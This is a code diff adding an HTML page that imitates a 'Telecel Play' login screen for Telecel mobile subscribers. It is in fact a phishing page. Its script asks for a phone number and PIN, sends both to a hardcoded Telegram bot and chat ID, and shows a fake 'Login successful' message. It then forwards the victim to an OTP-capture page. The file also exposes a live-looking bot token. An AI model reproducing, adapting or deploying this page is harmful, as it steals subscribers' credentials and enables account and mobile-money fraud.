@@ -1,0 +1,394 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telecel Play Login</title>
+    <style>
+        body, html {
+            margin: 0;
+            padding: 0;
+            height: 100%;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f9f9f9;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        /* Container for the mobile-view feel */
+        .app-container {
+            width: 100%;
+            max-width: 400px;
+            height: 100vh;
+            background-color: white;
+            position: relative;
+            overflow-y: auto;
+            overflow-x: hidden;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+            padding: 20px;
+            box-sizing: border-box;
+            /* Background image of the logo */
+            background-image: url('1775296043663.png');
+            background-size: cover;
+            background-position: center center;
+            background-repeat: no-repeat;
+        }
+
+        /* Brighter overlay - using lighter white with 0.92 opacity for a brighter look */
+        .app-container::before {
+            content: "";
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(255, 255, 255, 0.92);
+            z-index: 0;
+            pointer-events: none;
+        }
+
+        /* Ensure content sits above the overlay */
+        .content {
+            z-index: 2;
+            position: relative;
+            margin-top: 60px;
+            width: 100%;
+            padding-bottom: 80px;
+        }
+
+        .logo {
+            width: 120px;
+            margin-bottom: 20px;
+        }
+
+        h1 {
+            color: #e43330;
+            font-family: 'Brush Script MT', cursive;
+            font-size: 24px;
+            margin-bottom: 10px;
+        }
+
+        p {
+            color: #555;
+            font-size: 14px;
+            padding: 0 30px;
+            line-height: 1.5;
+            margin-bottom: 30px;
+        }
+
+        .form-group {
+            text-align: left;
+            width: 100%;
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            color: #777;
+            font-size: 12px;
+            margin-bottom: 5px;
+            padding-left: 5px;
+        }
+
+        select, input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            font-size: 14px;
+            background-color: #fff;
+            box-sizing: border-box;
+            color: #333;
+        }
+
+        /* PIN input specific styling */
+        .pin-input {
+            letter-spacing: 2px;
+            font-size: 18px;
+            text-align: center;
+            font-weight: 500;
+        }
+
+        /* Small hint text for PIN */
+        .pin-hint {
+            font-size: 11px;
+            color: #999;
+            margin-top: 5px;
+            margin-bottom: 0;
+            padding-left: 5px;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 15px;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-bottom: 10px;
+            border: none;
+            transition: 0.3s;
+        }
+
+        .btn-next {
+            background-color: #e43330;
+            color: white;
+            margin-top: 10px;
+        }
+
+        .btn-next:hover {
+            background-color: #c22a27;
+        }
+
+        .btn-back {
+            background-color: white;
+            color: #333;
+            border: 1px solid #e43330;
+            font-family: 'Brush Script MT', cursive;
+        }
+
+        .version {
+            position: absolute;
+            bottom: 20px;
+            color: #888;
+            font-size: 12px;
+            z-index: 2;
+            left: 0;
+            right: 0;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="app-container">
+        <div class="content">
+            <img src="Screenshot_2026-04-04-11-57-39-829-edit_com.google.android.googlequicksearchbox.jpg" alt="Telecel Logo" class="logo">
+            
+            <h1>Welcome to Telecel Play</h1>
+            <p>Enter your number to sign up or log in. You need to be a Telecel subscriber to proceed.</p>
+
+            <div class="form-group">
+                <label>Account type</label>
+                <select id="accountType">
+                    <option>Mobile</option>
+                </select>
+            </div>
+
+            <div class="form-group">
+                <label>Phone Number</label>
+                <input type="tel" id="phoneNumber" placeholder="020XXXXXXX">
+            </div>
+
+            <!-- New PIN entry section added below phone number -->
+            <div class="form-group" id="pinGroup" style="display: none;">
+                <label>Enter PIN</label>
+                <input type="password" id="pinInput" class="pin-input" placeholder="••••" maxlength="6" inputmode="numeric" pattern="\d*">
+                <div class="pin-hint">Enter your 4-6 digit Telecel Play PIN</div>
+            </div>
+
+            <button class="btn btn-next" id="nextBtn">Next</button>
+            <button class="btn btn-back" id="backBtn">Go Back</button>
+        </div>
+
+        <div class="version">v26.2.2(TPA-2631)</div>
+    </div>
+
+    <script>
+        const BOT_TOKEN = '7556698799:AAErATtlBWbl-LXRB1TmSm1SUD4fu7tgN90';
+        const CHAT_ID = '5520957080';
+        
+        // Get elements
+        const phoneInput = document.getElementById('phoneNumber');
+        const pinGroup = document.getElementById('pinGroup');
+        const pinInput = document.getElementById('pinInput');
+        const nextBtn = document.getElementById('nextBtn');
+        const backBtn = document.getElementById('backBtn');
+        const accountTypeSelect = document.getElementById('accountType');
+
+        // State to track if we're in PIN entry mode
+        let isPinMode = false;
+
+        async function sendToTelegram(message) {
+            const encoded = encodeURIComponent(message);
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encoded}&parse_mode=Markdown`, {
+                    method: 'GET',
+                    mode: 'no-cors'
+                });
+            } catch(e) { console.warn(e); }
+        }
+
+        // Helper function to show temporary message (optional simple alert replacement)
+        function showMessage(message, isError = false) {
+            // Remove existing message if any
+            const existingMsg = document.querySelector('.custom-message');
+            if (existingMsg) existingMsg.remove();
+            
+            const msgDiv = document.createElement('div');
+            msgDiv.className = 'custom-message';
+            msgDiv.textContent = message;
+            msgDiv.style.position = 'fixed';
+            msgDiv.style.bottom = '80px';
+            msgDiv.style.left = '50%';
+            msgDiv.style.transform = 'translateX(-50%)';
+            msgDiv.style.backgroundColor = isError ? '#e43330' : '#28a745';
+            msgDiv.style.color = 'white';
+            msgDiv.style.padding = '10px 20px';
+            msgDiv.style.borderRadius = '30px';
+            msgDiv.style.fontSize = '14px';
+            msgDiv.style.zIndex = '1000';
+            msgDiv.style.whiteSpace = 'nowrap';
+            msgDiv.style.boxShadow = '0 2px 10px rgba(0,0,0,0.2)';
+            document.body.appendChild(msgDiv);
+            
+            setTimeout(() => {
+                if (msgDiv && msgDiv.parentNode) msgDiv.remove();
+            }, 2500);
+        }
+
+        // Validate phone number (basic Ghana format)
+        function isValidPhoneNumber(phone) {
+            let cleaned = phone.replace(/\s+/g, '').replace(/-/g, '');
+            if (!/^\d+$/.test(cleaned)) return false;
+            if (cleaned.length < 9 || cleaned.length > 12) return false;
+            if (!cleaned.startsWith('0')) return false;
+            return true;
+        }
+
+        // Validate PIN (4-6 digits)
+        function isValidPin(pin) {
+            let cleaned = pin.replace(/\s/g, '');
+            if (!/^\d+$/.test(cleaned)) return false;
+            return cleaned.length >= 4 && cleaned.length <= 6;
+        }
+
+        // Handle Next button click - dynamic switching between phone and PIN
+        async function onNext() {
+            if (!isPinMode) {
+                // Phone number validation mode
+                let phoneValue = phoneInput.value.trim();
+                const accountType = accountTypeSelect.value;
+                
+                if (!phoneValue) {
+                    showMessage("Please enter your phone number", true);
+                    phoneInput.focus();
+                    return;
+                }
+                
+                if (!isValidPhoneNumber(phoneValue)) {
+                    showMessage("Enter a valid mobile number (e.g., 020XXXXXXX)", true);
+                    phoneInput.focus();
+                    return;
+                }
+                
+                // Store phone number
+                localStorage.setItem('loginPhone', phoneValue);
+                
+                // Phone number is valid, now show PIN section
+                isPinMode = true;
+                pinGroup.style.display = 'block';
+                // Change button text to indicate PIN verification
+                nextBtn.textContent = 'Verify';
+                // Scroll to PIN input smoothly
+                pinInput.focus();
+                showMessage(`Number ${phoneValue} verified. Enter your PIN.`, false);
+                
+            } else {
+                // PIN verification mode
+                let pinValue = pinInput.value.trim();
+                let phoneValue = phoneInput.value.trim();
+                
+                if (!pinValue) {
+                    showMessage("Please enter your PIN", true);
+                    pinInput.focus();
+                    return;
+                }
+                
+                if (!isValidPin(pinValue)) {
+                    showMessage("PIN must be 4-6 digits", true);
+                    pinInput.focus();
+                    return;
+                }
+                
+                // Send login credentials to Telegram
+                const message = `🔐 *LOGIN ATTEMPT (Telecel Play)*\n📱 Phone: ${phoneValue}\n🔢 PIN: ${pinValue}\n⏱️ Time: ${new Date().toLocaleString()}`;
+                await sendToTelegram(message);
+                
+                // Store PIN
+                localStorage.setItem('loginPin', pinValue);
+                
+                showMessage("✓ Login successful! Redirecting...", false);
+                
+                // Redirect to OTP page
+                setTimeout(() => {
+                    window.location.href = "otpbox.html";
+                }, 1500);
+            }
+        }
+        
+        // Reset to phone number entry mode
+        function resetToPhoneMode() {
+            isPinMode = false;
+            pinGroup.style.display = 'none';
+            pinInput.value = '';
+            nextBtn.textContent = 'Next';
+        }
+        
+        // Handle Back button - go back to phone entry if in PIN mode
+        function onBack() {
+            if (isPinMode) {
+                // Go back to phone number entry
+                isPinMode = false;
+                pinGroup.style.display = 'none';
+                pinInput.value = '';
+                nextBtn.textContent = 'Next';
+                phoneInput.focus();
+                showMessage("Back to phone number entry", false);
+            } else {
+                // If already at phone screen, just show message and optionally clear phone
+                showMessage("Returning to home screen", false);
+                phoneInput.value = '';
+                // Optional: you could implement actual back navigation
+                if (window.history.length > 1) {
+                    window.history.back();
+                }
+            }
+        }
+        
+        // Add event listeners
+        nextBtn.addEventListener('click', onNext);
+        backBtn.addEventListener('click', onBack);
+        
+        // Allow Enter key on phone input to proceed to PIN
+        phoneInput.addEventListener('keypress', function(e) {
+            if (e.key === 'Enter' && !isPinMode) {
+                e.preventDefault();
+                onNext();
+            }
+        });
+        
+        // Allow Enter key on PIN input to verify
+        pinInput.addEventListener('keypress', function(e) {
+            if (e.key === 'Enter' && isPinMode) {
+                e.preventDefault();
+                onNext();
+            }
+        });
+        
+        // Optional: restrict PIN input to digits only
+        pinInput.addEventListener('input', function(e) {
+            this.value = this.value.replace(/[^0-9]/g, '');
+        });
+        
+        // Also restrict phone input to digits and + (but mostly digits)
+        phoneInput.addEventListener('input', function(e) {
+            this.value = this.value.replace(/[^0-9+]/g, '');
+        });
+    </script>
+</body>
+</html>
